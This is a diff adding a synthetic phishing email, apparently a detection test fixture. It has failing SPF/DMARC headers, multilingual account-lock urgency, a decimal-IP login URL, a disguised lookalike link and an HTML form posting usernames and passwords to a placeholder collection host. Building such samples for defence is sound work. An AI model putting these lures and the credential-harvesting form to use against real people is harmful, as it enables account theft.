@@ -1,0 +1,33 @@
+Authentication-Results: mx.example.com;
+       spf=softfail smtp.mailfrom=alerts@secure-bank.example;
+       dkim=none;
+       dmarc=fail header.from=secure-bank.example
+Received: from relay.secure-bank.example (unknown [198.51.100.23])
+       by mx.example.com with ESMTP id 7Qp4Za; Tue, 24 Nov 2026 08:40:00 +0000
+Date: Tue, 24 Nov 2026 08:40:00 +0000
+From: =?utf-8?b?16nXmdeo15XXqiDXnNen15XXl9eV16o=?= <alerts@secure-bank.example>
+To: user@example.com
+Reply-To: help@support-desk.example
+Subject: =?utf-8?b?15fXqdeR15XXoNeaINeg16DXotecIC8g2KrZhSDYqti52YTZitmCINit2LPYp9io2YM=?=
+MIME-Version: 1.0
+Content-Type: multipart/alternative; boundary="sample-boundary"
+
+--sample-boundary
+Content-Type: text/plain; charset=utf-8
+Content-Transfer-Encoding: 8bit
+
+דחוף! חשבונך נחסם. יש לאמת את פרטיך תוך 24 שעות.
+عاجل: يرجى تأكيد حسابك خلال ٢٤ ساعة.
+Срочно! Ваша учетная запись заблокирована.
+Терміново! Ваш обліковий запис заблоковано.
+Urgent: verify now at http://3232235777/login
+--sample-boundary
+Content-Type: text/html; charset=utf-8
+Content-Transfer-Encoding: 8bit
+
+<html><body>
+<p>Your account is locked. Open the secure page:</p>
+<a href="https://secure-bank.example.login-check.example/verify">https://secure-bank.example/verify</a>
+<form action="https://collect.example/post"><input name="user"><input type="password" name="pass"></form>
+</body></html>
+--sample-boundary--
